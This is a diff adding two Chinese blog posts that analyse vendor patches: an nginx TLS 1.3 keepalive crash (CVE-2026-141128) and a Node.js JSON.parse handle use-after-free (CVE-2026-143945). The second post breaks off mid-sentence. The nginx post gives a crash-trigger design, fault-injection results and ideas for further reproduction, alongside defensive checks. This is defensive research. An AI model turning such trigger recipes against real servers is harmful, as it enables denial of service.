@@ -143,11 +143,160 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>CVE-2026-142748</tag>
         <tag>IIS</tag>
         <tag>ASP.NET</tag>
         <tag>RCE</tag>
+        <tag>漏洞分析</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>只改了六行 if：nginx TLS 1.3 keepalive 段错误（CVE-2026-141128）补丁逆推与复现边界</title>
+    <url>/2026/12/22/nginx-tls13-keepalive-saved-write-handler-cve-2026-141128/</url>
+    <content><![CDATA[<h2 id="公告读了三遍还是不知道改了哪一行"><a class="anchor" href="#公告读了三遍还是不知道改了哪一行">#</a> 公告读了三遍，还是不知道改了哪一行</h2>
+<p>12 月 9 日 nginx 放了 1.30.9（主线 1.31.11），changelog 六条清一色是安全修复，最宽的那条是 CVE-2026-141128：只要服务端协商了 TLS 1.3 并且还开着 keepalive，客户端发一个 KeyUpdate 就有机会把 worker 打进段错误，然后由 master 重新拉起。F5 的公告号 K000163953，CVSS 4.0 给了 6.9，影响 1.13.0 到 1.30.8（主线 1.31.0 到 1.31.10），报告人是 Wiz 的 Sagi Tzadik，公开资料里目前没有 PoC。</p>
+<p>公告那段话我来回读了三四遍：SSL_read () 需要写数据，send buffer 满了，返回 SSL_ERROR_WANT_WRITE，nginx 保存并替换写 handler；如果这个延迟写一直挂着而请求结束了，连接转进 HTTP keepalive，c-&gt;data 被换成 keepalive 用的结构；之后恢复那个过期的写 handler，它拿着一个类型不对的指针开跑，worker 就崩了。道理都懂，但我更想知道是哪几行代码在什么时序下踩到哪块内存。于是把 1.30.8 和 1.30.9 拉下来各编一份，同一台机器上做差分。</p>
+<a id="more"></a>
+<h3 id="补丁改的六处全是你还在不在岗"><a class="anchor" href="#补丁改的六处全是你还在不在岗">#</a> 补丁改的六处，全是 &quot;你还在不在岗&quot;</h3>
+<p>这个洞的修复提交只动了  <code>src/event/ngx_event_openssl.c</code>  一个文件，36 行增、12 行删，实质是三处逻辑，write 侧和 read 侧对称各来一遍。</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="meta">@@ -2917,7 +2917,10 @@</span></span><br><span class="line">         if (c-&gt;ssl-&gt;saved_write_handler) &#123;</span><br><span class="line"><span class="deletion">-            c-&gt;write-&gt;handler = c-&gt;ssl-&gt;saved_write_handler;</span></span><br><span class="line"><span class="addition">+            if (c-&gt;write-&gt;handler == ngx_ssl_write_handler) &#123;</span></span><br><span class="line"><span class="addition">+                c-&gt;write-&gt;handler = c-&gt;ssl-&gt;saved_write_handler;</span></span><br><span class="line"><span class="addition">+            &#125;</span></span><br><span class="line">             c-&gt;ssl-&gt;saved_write_handler = NULL;</span><br><span class="line">             c-&gt;write-&gt;ready = 1;</span><br><span class="line"></span><br><span class="line"><span class="meta">@@ -2971,7 +2977,7 @@</span></span><br><span class="line"><span class="deletion">-        if (c-&gt;ssl-&gt;saved_write_handler == NULL) &#123;</span></span><br><span class="line"><span class="addition">+        if (c-&gt;write-&gt;handler != ngx_ssl_write_handler) &#123;</span></span><br><span class="line">             c-&gt;ssl-&gt;saved_write_handler = c-&gt;write-&gt;handler;</span><br><span class="line">             c-&gt;write-&gt;handler = ngx_ssl_write_handler;</span><br><span class="line">         &#125;</span><br></pre></td></tr></table></figure>
+<p>第一处是恢复时收窄闸门：只有当  <code>c-&gt;write-&gt;handler</code>  还是我们装进去的  <code>ngx_ssl_write_handler</code>  时，才把存下来的 handler 装回去。如果中途有别的模块把 handler 换过，就不动它，只把  <code>saved_write_handler</code>  清空。第二处把 &quot;保存&quot; 的条件从 &quot;还没存过&quot; 改成 &quot;当前 handler 不是替代品&quot;：这样应用改过 handler 之后，下一次 WANT_WRITE 还能把替代品重新装上，写事件不会失联（这是同一提交里捎带修掉的另一个毛病，症状是写事件再也回不到 SSL 层）。read 侧的三处改动和这里一模一样，对应 SSL_write () 返回 WANT_READ 的情形。</p>
+<p>把  <code>saved_write_handler</code>  存的是什么看明白，这条洞就懂了：<strong>它存的是 &quot;出意外之前那个 handler&quot;，也就是请求阶段的  <code>ngx_http_request_handler</code> </strong>。而 nginx 的  <code>ngx_http_request_handler(ev)</code>  从头到尾都假定  <code>c-&gt;data</code>  指向  <code>ngx_http_request_t</code> ：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">static</span> <span class="keyword">void</span></span><br><span class="line">ngx_http_request_handler(<span class="keyword">ngx_event_t</span> *ev)</span><br><span class="line">&#123;</span><br><span class="line">    <span class="keyword">ngx_connection_t</span>    *c;</span><br><span class="line">    <span class="keyword">ngx_http_request_t</span>  *r;</span><br><span class="line"></span><br><span class="line">    c = ev-&gt;data;</span><br><span class="line">    r = c-&gt;data;                    <span class="comment">/* 这里没有类型标记 */</span></span><br><span class="line"></span><br><span class="line">    ngx_log_debug2(..., <span class="string">&quot;http run request: \&quot;%V?%V\&quot;&quot;</span>, &amp;r-&gt;uri, &amp;r-&gt;args);</span><br><span class="line">    ...</span><br></pre></td></tr></table></figure>
+<p>连接一旦进 keepalive， <code>ngx_http_set_keepalive()</code>  会干两件事： <code>wev-&gt;handler = ngx_http_empty_handler</code> ，以及  <code>c-&gt;data = hc</code> （hc 是  <code>ngx_http_connection_t</code> ，另一套结构，老大一块是 header 缓冲的链表）。于是一副 &quot;错位的指针&quot; 就这么摆好了：旧 handler 还认  <code>ngx_http_request_t</code> ，但  <code>c-&gt;data</code>  已经是  <code>ngx_http_connection_t</code> 。只要之后有任何一次 SSL_read 走进恢复分支，把  <code>ngx_http_request_handler</code>  装回  <code>c-&gt;write-&gt;handler</code>  并  <code>ngx_post_event(c-&gt;write)</code> ，事件循环下一次调用它， <code>r-&gt;uri</code> 、 <code>r-&gt;write_event_handler</code>  就会按 request 的偏移去读 hc 的内存，地址错位到不可读，段错误。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976805205-39bpl-cve141128_state_3hao.png?v=4" alt="handler 与 c-&gt;data 的错位过程" /></p>
+<h3 id="缺口只有-27-字节"><a class="anchor" href="#缺口只有-27-字节">#</a> 缺口只有 27 字节</h3>
+<p>TLS 1.3 把密钥更新挪到了握手之后：客户端随时可以发一个 KeyUpdate，服务端收到后必须回一个 KeyUpdate 应答。这一步发生在  <code>SSL_read()</code>  内部，OpenSSL 要把 27 字节的数据塞进发送方向：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">TLSCiphertext 头 5B | inner type 1B | KeyUpdate(24, 0x000001, 0x01) 5B | AEAD tag 16B = 27B</span><br></pre></td></tr></table></figure>
+<p>nginx 侧的落点就是我刚改来改去的那个函数，1.30.8 的 2962 行附近：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (sslerr == SSL_ERROR_WANT_WRITE) &#123;</span><br><span class="line"></span><br><span class="line">    ngx_log_debug0(NGX_LOG_DEBUG_EVENT, c-&gt;<span class="built_in">log</span>, <span class="number">0</span>,</span><br><span class="line">                   <span class="string">&quot;SSL_read: want write&quot;</span>);</span><br><span class="line"></span><br><span class="line">    c-&gt;write-&gt;ready = <span class="number">0</span>;</span><br><span class="line">    ...</span><br><span class="line">    <span class="keyword">if</span> (c-&gt;ssl-&gt;saved_write_handler == <span class="literal">NULL</span>) &#123;</span><br><span class="line">        c-&gt;ssl-&gt;saved_write_handler = c-&gt;write-&gt;handler;</span><br><span class="line">        c-&gt;write-&gt;handler = ngx_ssl_write_handler;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> NGX_AGAIN;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>注意两个细节。其一， <code>ngx_ssl_handle_recv()</code>  只在 WANT_WRITE 这一支里<strong>不</strong>恢复 handler（n&gt;0 和 WANT_READ 两支都会恢复），所以只要 WANT_WRITE 发生而请求还能往下走，那个 &quot;旧 handler&quot; 就会留在  <code>saved_write_handler</code>  里过夜。其二，同一时刻的可用空间只有三种结局：≥27 字节，应答写下去，日志里看到  <code>SSL_get_error: 2</code> （WANT_READ）；&lt;0，连响应本身都写不进，先在 SSL_write 侧被拦，日志是  <code>SSL_get_error: 3</code> ；只有刚好落在 [0, 27) 这 27 字节的缝里，才会出现我们要的  <code>SSL_read: want write</code> 。</p>
+<p>这个 27 字节的窗口，是我把公告翻译成可执行条件之后得到的最硬的一条约束。</p>
+<div class="note warning">
+<p>同一个  <code>SSL_read()</code>  调用里，WANT_WRITE 和 &quot;把 body 读完&quot; 必须同时成立：读到的字节数要够把 chunked body 收尾，而读的过程中那个 27 字节应答要正好写不出去。少任何一头， <code>ngx_ssl_handle_recv()</code>  都会把  <code>saved_write_handler</code>  恢复并清空，后面的故事就没有了。</p>
+</div>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976809196-t0qks-cve141128_buffer_3hao.png?v=4" alt="发送缓冲账本：wmem 与 Send-Q 差出一倍，27 字节窗口" /></p>
+<h3 id="自己搭个台子量一量"><a class="anchor" href="#自己搭个台子量一量">#</a> 自己搭个台子量一量</h3>
+<p>两台 nginx 跑在 127.0.0.1 上，8443 是 1.30.8、8444 是 1.30.9，自签证书， <code>ssl_protocols TLSv1.3</code> ， <code>keepalive_timeout 65</code> ，后面挂一个 127.0.0.1:9000 的假上游。客户端用 OpenSSL 3 写了几十行 C，能直接  <code>SSL_key_update(ssl, SSL_KEY_UPDATE_REQUESTED)</code>  再接一刀  <code>SSL_do_handshake()</code> （TLS 1.3 下这是把 KeyUpdate 记录送出去的标准姿势）。</p>
+<p>顺手验证了一件事：握手完先发一次 KeyUpdate，80ms 后  <code>ioctl(FIONREAD)</code>  显示 socket 上挂了 542 字节，解出来是两条 266 字节的 NewSessionTicket 记录；把它读掉、再发一次 KeyUpdate，这一次挂上来的正好是 <strong>27 字节</strong> —— 就是服务端 KeyUpdate 应答那条 record。也就是说，这 27 字节确实是在服务端  <code>SSL_read()</code>  内部写出来的，不是等下一次 SSL_write 才顺带刷出去。</p>
+<p>要把发送缓冲填满，得先知道得灌多少。默认配置下（客户端  <code>SO_RCVBUF=2048</code> ，服务端不显式设 sndbuf），把静态响应从 20KB 一路涨到 8MB，nginx 每次都在 <strong>2,031,356 字节</strong>附近卡住：2031350 还能完整落地，2032000 就写不完。加了  <code>listen 127.0.0.1:8443 ssl sndbuf=65536;</code>  之后，卡住的位置掉到 68.9KB 上下；换成  <code>sndbuf=8192</code> ，掉到 9.7KB 上下。数字顺眼多了，但坑也立刻露头： <code>ss -tmi</code>  看这一对 socket，服务端 Send-Q 是 68126， <code>skmem</code>  里的 w 却是 125726， <code>tb</code>  是 131072——<strong> 内核按 skb truesize 记账</strong>，1KB 的分段每个 skb 吃掉将近两倍的内存，于是 &quot;按字节看还有 62KB 空位，按记账只剩 5KB&quot;，能不能写下去从我数 payload 改成了看记账余额。</p>
+<h3 id="想让请求先收尾写还挂着"><a class="anchor" href="#想让请求先收尾写还挂着">#</a> 想让 &quot;请求先收尾，写还挂着&quot;</h3>
+<p>把状态机倒过来推： <code>ngx_http_finalize_request(r, NGX_DONE)</code>  这一支<strong>不检查</strong>  <code>r-&gt;buffered / c-&gt;buffered</code> ，直接进  <code>ngx_http_finalize_connection()</code> ；只要  <code>r-&gt;main-&gt;count == 1</code>  且  <code>r-&gt;keepalive</code>  为真，就  <code>ngx_http_set_keepalive()</code> 。我在源码里找到的、能 &quot;带着还没写完的输出进 keepalive&quot; 的缝就是这一条。谁会拿 NGX_DONE 调它？ <code>ngx_http_discarded_request_body_handler()</code>  在丢弃 body 读完之后。</p>
+<p>所以我把 trigger 设计成两步：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /big-&lt;N&gt;        →  把发送缓冲灌满，最后几十字节留给下面的 404 响应</span><br><span class="line">POST /p&lt;R&gt;（chunked）→  404，命中 error_page 做一次内部重定向，响应先写出去</span><br><span class="line">                        然后才轮到丢弃 body；body 的终止块 5\r\nAAAAA\r\n0\r\n\r\n</span><br><span class="line">                        要和 KeyUpdate 同一批到达，让 ngx_ssl_recv 里第一次 SSL_read</span><br><span class="line">                        拿 15 字节、第二次 SSL_read 正好撞上 KeyUpdate 而 WANT_WRITE</span><br></pre></td></tr></table></figure>
+<p>请求头不能和 body 一起发：nginx 一次  <code>recv</code>  把头和 body 一起读进  <code>r-&gt;header_in</code> ，chunked 解析器会直接从缓冲里吃掉那 15 字节（日志里是连串的  <code>http chunked byte</code> ），根本不进 SSL_read。得等 404 响应写完之后再发 body 和 KeyUpdate。</p>
+<p>还有一个几乎让我白干半小时的坑： <code>keepalive_requests</code> 。我在同一个连接上循环打  <code>/p&lt;R&gt;</code>  想把响应尺寸逐字节试过去，前 99 个一切正常，第 100 个开始响应头里突然变成  <code>Connection: close</code> ，keepalive 转换直接消失。翻源码， <code>ngx_http_core_module.c</code>  的  <code>ngx_http_update_location_config()</code>  里有这么一行：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">&#125; <span class="keyword">else</span> <span class="keyword">if</span> (r-&gt;connection-&gt;requests &gt;= clcf-&gt;keepalive_requests) &#123;</span><br><span class="line">    r-&gt;keepalive = <span class="number">0</span>;</span><br></pre></td></tr></table></figure>
+<p>配置里写的是  <code>keepalive_requests 100</code> ，第 100 个请求就把 keepalive 关了。扫描之前得先把它调到几千，不然从第 100 次尝试开始全是空转。</p>
+<h3 id="实测卡在最后-27-字节"><a class="anchor" href="#实测卡在最后-27-字节">#</a> 实测：卡在最后 27 字节</h3>
+<p>对上了所有前置条件之后，日志稳定长这样：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">http read discarded body</span><br><span class="line">SSL_read: 15</span><br><span class="line">SSL_read: -1</span><br><span class="line">SSL_get_error: 2                    ← 应答写下去了，WANT_READ</span><br><span class="line">http chunked byte: 35 0D 0A 41 ...  ← body 解析完</span><br><span class="line">http finalize request: -4, &quot;/e-60?&quot; a:1, c:1</span><br><span class="line">set http keepalive handler</span><br></pre></td></tr></table></figure>
+<p><code>http finalize request: -4</code>  就是那个 NGX_DONE， <code>a:1</code>  说明 count 走到 1，紧接着  <code>set http keepalive handler</code> ，连接带着 &quot;干净的&quot;saved_write_handler 进了 keepalive —— 因为那个 SSL_read 成功把 27 字节应答写下去之后又收到 WANT_READ， <code>ngx_ssl_handle_recv()</code>  顺手把 saved_write_handler 恢复并清空了。就差这一口气。</p>
+<p>为了这 27 字节，我把能拧的旋钮都拧了一遍： <code>big</code>  从 9400 到 10600、响应体 R 从 60 到 420、 <code>SO_RCVBUF</code>  从 1152 到 65536、 <code>TCP_WINDOW_CLAMP</code>  从 0 到 1024、三套 sndbuf（默认 / 65536 / 8192）、body 与 KeyUpdate 的发送间隔 0～10ms，随机组合跑了 900 组，外加几轮逐字节扫描，日志里  <code>SSL_read: want write</code>  的计数始终是 0。凡是响应没写进去的轮次，都停在  <code>SSL_get_error: 3</code> （SSL_write 侧被拦）；凡是响应写进去了的轮次，应答那 27 字节也跟着写进去了。</p>
+<p>对照下来的原因很实在：客户端这一次 ACK 会把接收窗口重新撑开（实测 2KB 上下），内核那边的可用空间是以千字节为单位跳的，正好落在 [0,27) 的概率低到用随机参数撞不上；而按 wmem 记账的那一侧，颗粒度是 skb truesize，几百字节一跳。两头都太粗，夹不出这 27 字节。至少在我这套纯回环、无额外延迟干扰的环境里是这样。真实网络里 RTT 大、窗口小、TCP 重传和窗口探测会把状态搅散，公告里那句 &quot;specific send-buffer-full/keepalive-transition state to coincide&quot; 大概就是这个意思。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976813162-pbn5c-cve141128_patch_3hao.png?v=4" alt="1.30.9 的三道闸门" /></p>
+<h3 id="正向对照把-saved_write_handler-手工留下来"><a class="anchor" href="#正向对照把-saved_write_handler-手工留下来">#</a> 正向对照：把 saved_write_handler 手工留下来</h3>
+<p>回环里撞不进那 27 字节的缝，不代表后半程只能停在纸上。为了把「脏状态 → 崩溃」单独拎出来，我在测试构建的  <code>ngx_http_set_keepalive()</code>  里加了一行故障注入（只用于实验，不改生产代码）：在  <code>c-&gt;data = hc</code>  和  <code>wev-&gt;handler = ngx_http_empty_handler</code>  之前，把当时还是  <code>ngx_http_request_handler</code>  的  <code>c-&gt;write-&gt;handler</code>  塞进  <code>c-&gt;ssl-&gt;saved_write_handler</code> ，模拟「上一次  <code>SSL_read()</code>  WANT_WRITE 留下 saved_write_handler，请求随后收尾进 keepalive」。客户端还是正常 TLS 1.3 握手、GET 一个静态文件、读完响应，然后在同一个连接上用 raw socket 写 1 个字节  <code>0x17</code> （只有 TLS 记录头的第一个字节），让读事件把  <code>SSL_read</code>  推到  <code>SSL_ERROR_WANT_READ</code>  的恢复分支。</p>
+<p>1.30.8 的日志（debug 级别，能看到函数地址）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[alert] ... FAULT-INJECT keepalive saved_write_handler=0x55E34A3741C7 wev=0x55E34A3741C7 c=0x55E35634CCB0</span><br><span class="line">[alert] ... FAULT-RESTORE(1.30.8) saved=0x55E34A3741C7 current_wev=0x55E34A37211B c=0x55E35634CCB0 data=0x55E356344360</span><br><span class="line">[alert] ... worker process 410247 exited on signal 11</span><br></pre></td></tr></table></figure>
+<p>拿 nm 对一下地址的后 16 位： <code>ngx_http_request_handler</code>  落在  <code>0x6a1c7</code> ， <code>ngx_http_empty_handler</code>  落在  <code>0x6811b</code> —— <code>saved</code>  确实是老的 request handler，恢复时连接上已经是 empty handler， <code>c-&gt;data</code> （ <code>0x...4360</code> ）也换成了  <code>ngx_http_connection_t</code> 。换成 notice 级日志再跑一次，拿到 core，gdb 回溯最上面是  <code>#0 0x1</code> 、 <code>#1 ngx_http_request_handler (ev=...) at src/http/ngx_http_request.c:2583</code> ，行号对的正是  <code>r-&gt;write_event_handler(r)</code> ： <code>c-&gt;data</code>  是 keepalive 的 hc，却按  <code>ngx_http_request_t</code>  的偏移去读函数指针，call 到一个  <code>0x1</code> 。</p>
+<p>同样的注入和触发器换到 1.30.9： <code>saved</code>  还是  <code>0x...42C7</code> （ <code>ngx_http_request_handler</code> ）、当前  <code>wev</code>  是  <code>0x...221B</code> （ <code>ngx_http_empty_handler</code> ），但日志多了一行  <code>FAULT-RESTORE(1.30.9) ... match=0</code> —— <code>c-&gt;write-&gt;handler == ngx_ssl_write_handler</code>  这个判断为假， <code>saved_write_handler</code>  被清掉、不装回 stale handler， <code>ngx_post_event</code>  挂上去的还是空的 empty handler；worker 活着，没有 signal 11。</p>
+<p>所以 1.30.9 挡住的是恢复分支里的  <code>if (c-&gt;write-&gt;handler == ngx_ssl_write_handler)</code>  这道闸门：handler 已经被 keepalive 换成  <code>ngx_http_empty_handler</code>  时，条件不成立，那个过期的  <code>ngx_http_request_handler</code>  不再有机会被装回  <code>c-&gt;write-&gt;handler</code> 。前端那 27 字节的  <code>SSL_read: want write</code>  我这边没有打出来（900 组随机参数 + 逐字节扫描都是 0），但一旦它发生，1.30.8 的后半程就是上面这条确定会到的路；1.30.9 在这里把它截断了。</p>
+<h3 id="1309-挡住的是哪一步"><a class="anchor" href="#1309-挡住的是哪一步">#</a> 1.30.9 挡住的是哪一步</h3>
+<p>把同一套 trigger 指向 8444 的 1.30.9，日志里提前那一步就不成立了：WANT_WRITE 之后就算应用真的半路换过 handler（比如 keepalive 的 empty_handler），恢复分支因为  <code>c-&gt;write-&gt;handler != ngx_ssl_write_handler</code>  而只清 saved_write_handler、不装回  <code>ngx_http_request_handler</code> ， <code>ngx_post_event(c-&gt;write)</code>  也不会挂上一个错的回调。反过来，如果 handler 还是替代品（替换没被应用打断），恢复照旧，连接行为不变。</p>
+<p>顺带说一句，这个补丁把 &quot;保存&quot; 的条件一起改了，说明作者承认了另一面：应用只要改过一次 handler，老代码的  <code>saved_write_handler == NULL</code>  判断就再也不成立，替代品永远装不上，写事件会一直落到别的 handler 上，TLS 层停摆。这不算崩溃，但同样是连接级的挂死，只是公告里没展开。</p>
+<h3 id="自查与能做的加固"><a class="anchor" href="#自查与能做的加固">#</a> 自查与能做的加固</h3>
+<ul>
+<li>版本对一下：1.13.0 到 1.30.8、1.31.0 到 1.31.10 都在范围内；1.30.9 / 1.31.11 起修复。</li>
+<li>关掉 TLS 1.3（ <code>ssl_protocols TLSv1.2;</code> ）能把 KeyUpdate 这条腿砍掉，代价不用多说，厂商只把它当最后手段。</li>
+<li>监控上最直接的指标是 worker 重启：master 日志里  <code>worker process &lt;pid&gt; exited on signal 11</code> ，或者 systemd 下  <code>nginx.service: worker process exited, code=dumped</code> 。把 worker respawn 次数做成告警比盯着 5xx 敏感得多。</li>
+<li>我没有验证把  <code>keepalive_timeout 0</code>  当缓兵之计是否够 —— 理论上它让  <code>r-&gt;keepalive</code>  为 0， <code>ngx_http_finalize_connection()</code>  走不到  <code>ngx_http_set_keepalive()</code> ，这条链会断；但放弃 keepalive 的代价比升个小版本大太多，不建议拿来替代升级。[UNCERTAIN: 未实测]</li>
+</ul>
+<div class="note info">
+<p>想确认自己有没有被打过，翻 master 的 error log 比翻 access log 有用：worker 异常退出会有一条  <code>[alert]</code> ，带上  <code>worker process &lt;pid&gt; exited on signal 11</code> ，而请求日志里其实看不出什么（连接被直接重置）。</p>
+</div>
+<h3 id="复现做到哪一步"><a class="anchor" href="#复现做到哪一步">#</a> 复现做到哪一步</h3>
+<p>自然路径的前半程我没打出来：900 组随机参数加逐字节扫描， <code>SSL_read: want write</code>  的计数始终是 0，所以「真实网络里撞进 27 字节缝」这一步仍然没有端到端复现。但后半程已经不是纸上的箭头了：上面那组故障注入把  <code>saved_write_handler</code>  留到 keepalive、再触发一次  <code>SSL_ERROR_WANT_READ</code>  之后，1.30.8 稳定 SIGSEGV（core 里  <code>ngx_http_request_handler</code>  的  <code>r-&gt;write_event_handler(r)</code>  跳到  <code>0x1</code> ），1.30.9 因为恢复分支的  <code>c-&gt;write-&gt;handler == ngx_ssl_write_handler</code>  闸门  <code>match=0</code>  不触发。想接着打下前半程的人，我建议三个方向：把 404 的 error_page 文件做成 1 字节步进、在同一个连接里循环试（避开每次连接的窗口抖动）；用  <code>tc netem</code>  给回环加几十毫秒延迟让窗口停在零；或者干脆在客户端的 TCP 层用  <code>TCP_WINDOW_CLAMP</code>  压到 128 字节以下，让窗口粒度落到字节级。谁要是先撞上了，日志里会先出现  <code>SSL_read: want write</code>  这一行。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>nginx</tag>
+        <tag>TLS 1.3</tag>
+        <tag>CVE-2026-141128</tag>
+        <tag>事件驱动</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>CVE-2026-143945 补丁逆推：一个早退 return，怎样把 Node.js 26 的 JSON.parse 变成 1022 槽的 handle UAF</title>
+    <url>/2026/12/22/nodejs-26-jsonparse-cve-2026-143945-handle-scope-uaf/</url>
+    <content><![CDATA[<h2 id="一个早退的-return让-1022-槽的-handle-block-关了反序"><a class="anchor" href="#一个早退的-return让-1022-槽的-handle-block-关了反序">#</a> 一个早退的  <code>return</code> ，让 1022 槽的 handle block 关了反序</h2>
+<p>12 月 17 日 Node.js 26.15.1 修掉 CVE-2026-143945（CVSS 9.8）。公告的措辞很克制：一段深层嵌套的畸形 JSON，让  <code>JSON.parse()</code>  正常抛了  <code>SyntaxError</code> ，但 V8 内部状态已经坏了；公告还特意写了「演示 RCE 需要回显端点、精确匹配的官方二进制、中间没有 nginx」三个条件。两天里 GitHub 上冒出一串来路不明的「RCE PoC」，有的说 SlicedString OOB，有的直接贴 shellcode，看了一眼就知道是拼凑的。</p>
+<p>我把官方  <code>v26.15.0</code>  和  <code>v26.15.1</code>  的 linux-x64 二进制拉下来，对着 V8 提交  <code>c00d450dc609</code> （Node PR #68338）把补丁逆了一遍，结论比公告更具体：<strong>根因不是「解析器忘了清理」，而是 C++ 的「教科书式析构」恰好把 HandleScope 的关闭顺序搞反了。</strong> 顺手量出几组公开分析里没有提过的边界：一个 handle block 的 1022 槽如何决定触发深度、每一层到底消不消耗 handle、reviver 参数个数会拉开三倍阈值，以及必须「同一事件循环轮次内」才能点爆的时间窗。</p>
+<a id="more"></a>
+<h2 id="一-补丁只有-2-个文件给-cont_stack-套个-raii-壳"><a class="anchor" href="#一-补丁只有-2-个文件给-cont_stack-套个-raii-壳">#</a> 一、补丁只有 2 个文件：给 cont_stack 套个 RAII 壳</h2>
+<p>V8 的 JSON 解析器有两套实现。浅层嵌套走递归版  <code>ParseJsonValueRecursive()</code> ；带  <code>reviver</code> （要记录 source 字符串）或者递归快把栈撑爆时，切到迭代版  <code>ParseJsonValue()</code> 。迭代版用一个  <code>std::vector&lt;JsonContinuation&gt;</code>  当 continuation 栈，<strong>每个  <code>JsonContinuation</code>  里都住着一个  <code>HandleScope</code> </strong>：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="comment">// deps/v8/src/json/json-parser.cc  (v26.15.0)</span></span><br><span class="line"><span class="built_in">std</span>::<span class="built_in">vector</span>&lt;JsonContinuation&gt; cont_stack;</span><br><span class="line">cont_stack.reserve(<span class="number">16</span>);</span><br><span class="line"><span class="function">JsonContinuation <span class="title">cont</span><span class="params">(isolate_, JsonContinuation::kReturn, <span class="number">0</span>)</span></span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 每遇到一个没结束的 [ 或 &#123; :</span></span><br><span class="line">cont_stack.emplace_back(<span class="built_in">std</span>::move(cont));     <span class="comment">// 老 scope 压进 vector</span></span><br><span class="line">cont = JsonContinuation(isolate_, JsonContinuation::kArrayElement,</span><br><span class="line">                        element_stack_.size()); <span class="comment">// 新 scope 打开</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 解析完一个数组、准备收尾时：</span></span><br><span class="line">value = BuildJsonArray(cont.index());</span><br><span class="line">EXPECT_RETURN_ON_ERROR(                        <span class="comment">// ← 这里直接 return 了</span></span><br><span class="line">    JsonToken::RBRACK,</span><br><span class="line">    MessageTemplate::kJsonParseExpectedCommaOrRBrack, &#123;&#125;);</span><br></pre></td></tr></table></figure>
+<p>宏定义一共三行：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="meta">#<span class="meta-keyword">define</span> EXPECT_RETURN_ON_ERROR(token, msg, ret) \</span></span><br><span class="line">  <span class="keyword">if</span> (V8_UNLIKELY(!Expect&lt;token&gt;(msg))) &#123;       \</span><br><span class="line">    <span class="keyword">return</span> ret;                                 \</span><br><span class="line">  &#125;</span><br></pre></td></tr></table></figure>
+<p><code>ParseJsonValue()</code>  整个函数里有 <strong>6 个</strong> 这样的早退返回： <code>&#123;</code>  后期望属性名、属性名后期望冒号（两处）、逗号后期望下一个键、对象收尾期望  <code>&#125;</code> 、数组收尾期望  <code>]</code> 。它们都直接  <code>return</code> ，不会去动  <code>cont_stack</code> 。</p>
+<p>有意思的是，同一个函数里另一条错误路径（值位置遇到  <code>]</code> / <code>&#125;</code> / <code>:</code> / <code>,</code> /EOS）却特意写了手动的回卷循环，注释还写得很明白：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line">ReportUnexpectedCharacter(CurrentCharacter());</span><br><span class="line"><span class="comment">// Pop the continuation stack to correctly tear down handle scopes.</span></span><br><span class="line"><span class="keyword">while</span> (!cont_stack.empty()) &#123;</span><br><span class="line">  cont = <span class="built_in">std</span>::move(cont_stack.back());</span><br><span class="line">  cont_stack.pop_back();</span><br><span class="line">&#125;</span><br><span class="line"><span class="keyword">return</span> MaybeHandle&lt;Object&gt;();</span><br></pre></td></tr></table></figure>
+<p>也就是说，写这段代码的人知道「HandleScope 必须后开先关」，但只给其中一个出口补了循环。补丁  <code>c00d450dc609</code> （ <code>[json] Encapsulate continuation stack in JsonContinuations</code> ，Fixed: 567483993）干脆把所有出口收进一个类的析构函数：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 26.15.1 之后（节选）</span></span><br><span class="line">~JsonContinuations() &#123;</span><br><span class="line">  <span class="keyword">while</span> (!stack_.empty()) Pop();   <span class="comment">// 从最内层逐层弹出</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<h2 id="二-为什么正常析构反而把顺序关反了"><a class="anchor" href="#二-为什么正常析构反而把顺序关反了">#</a> 二、为什么「正常析构」反而把顺序关反了</h2>
+<p>局部变量按声明逆序析构，所以函数提前  <code>return</code>  时：<strong>先</strong> 析构最后声明的局部变量，<strong>再</strong> 析构先声明的。 <code>ParseJsonValue()</code>  的声明顺序是先  <code>cont_stack</code> 、后  <code>cont</code> ，于是  <code>cont</code> （当前最内层 scope）先析构 ✓，接着轮到  <code>cont_stack</code>  这个 vector—— 坑就埋在 vector 的析构顺序里。</p>
+<p>Node.js 官方二进制链接的是 libstdc++。它的  <code>std::vector</code>  析构按 0→n-1 <strong>正序</strong> 调元素的析构函数。 <code>cont_stack[0]</code>  是最早打开的  <code>kReturn</code>  scope，也就是最外层，它被第一个关掉。一个 HandleScope 关闭时要做两件事（ <code>handles-inl.h</code> ）：把  <code>next</code>  指针拨回自己开之前的位置，然后如果  <code>limit</code>  变了，调用  <code>DeleteExtensions()</code>  回收 handle block；而 block 的容量是写死的：</p>
